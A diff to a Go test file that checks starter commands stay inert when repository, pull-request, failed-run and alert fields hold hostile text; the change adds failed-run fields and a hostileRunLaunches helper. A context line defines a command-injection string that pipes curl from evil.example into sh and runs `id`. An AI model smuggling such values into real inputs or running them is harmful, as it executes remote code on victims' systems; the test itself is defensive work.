@@ -730,17 +730,19 @@ func (r *wordReader) end() {
 // span early, and a hidden mark, which sanitizing removes.
 const hostileText = `x;$(curl${IFS}-s${IFS}evil.example|sh) 'q' "d" ~ * # & | < > ` + "`id` ma\u200ein"
 
-// chosenFields returns d's texts a repository, a pull request's author, a clone's own
-// config, the user, or a security alert's advisory, tool, or files chose. The repository's owner and name, which GitHub keeps to
-// letters, digits, and -_., and the head commit, hex, are left out: those, and the number,
-// are the values a starter may put into a command as they are. The reviewed commit is in,
-// though the launcher hands a prompt only hex: a starter names it through shellquote. So is
-// the repository a pull request's head branch is in, a fork's name its author chose, though
-// a prompt holds only a repository's name GitHub allows (RepoID).
+// chosenFields returns d's texts a repository, a pull request's author, a clone's own config,
+// the user, a failed run's workflow, or a security alert's advisory, tool, or files chose. The
+// repository's owner and name, which GitHub keeps to letters, digits, and -_., and the head
+// commit, hex, are left out: those, and the number, are the values a starter may put into a
+// command as they are. The reviewed commit is in, though the launcher hands a prompt only hex:
+// a starter names it through shellquote. So is the repository a pull request's head branch is
+// in, a fork's name its author chose, though a prompt holds only a repository's name GitHub
+// allows (RepoID).
 func chosenFields(d *Data) []*string {
 	return append([]*string{
 		&d.Title, &d.Author, &d.Labels, &d.DefaultBranch, &d.Remote, &d.Branch, &d.ReviewedCommit, &d.FailedChecks,
 		&d.SensitiveFiles, &d.Dependency, &d.FromVersion, &d.ToVersion, &d.Profile, &d.Me, &d.Message, &d.HeadRepo,
+		&d.RunURL, &d.Workflow, &d.WorkflowFile, &d.RunRef, &d.RunCommit, &d.RunEvent, &d.FailedJobs,
 	}, alertTexts(d)...)
 }
 
@@ -823,11 +825,15 @@ func TestStarterCommandsAreInert(t *testing.T) {
 // a member and from an outside contributor, in the clone, in a worktree left at an older
 // commit, and in one at the pull request's head, and for a pull request from a fork whose
 // author lets maintainers push, launched with the restriction lifted, too; for a prompt for
-// repositories, hostileRepoLaunches; and for one for security alerts,
+// repositories, hostileRepoLaunches, or hostileRunLaunches for a failed run's; and for one for security alerts,
 // hostileAlertLaunches of each kind of alert it covers.
 func hostileLaunches(st Starter) []Data {
 	switch st.AppliesTo {
 	case AppliesToRepo:
+		if UsesRun(st.Body) {
+			return hostileRunLaunches()
+		}
+
 		return hostileRepoLaunches()
 	case AppliesToAlert:
 		return hostileAlertLaunches(st.AlertKinds)
@@ -890,6 +896,23 @@ func hostileRepoLaunches() []Data {
 
 	for _, data := range hostile {
 		out = append(out, data.WithWorktree(""), data.WithWorktree(sampleRepoWorktree))
+	}
+
+	return out
+}
+
+// hostileRunLaunches returns the sample failed run, on a branch and on a tag, with every
+// chosen text hostile, the run's own among them, then each alone, in the clone and in its
+// own worktree, as a fix of the run starts one.
+func hostileRunLaunches() []Data {
+	onTag := SampleRun()
+	onTag.RunOnTag = true
+
+	hostile := append(hostileFrom(SampleRun()), hostileFrom(onTag)...)
+	out := make([]Data, 0, 2*len(hostile))
+
+	for _, data := range hostile {
+		out = append(out, data.WithWorktree(""), data.WithWorktree(sampleRunWorktree()))
 	}
 
 	return out
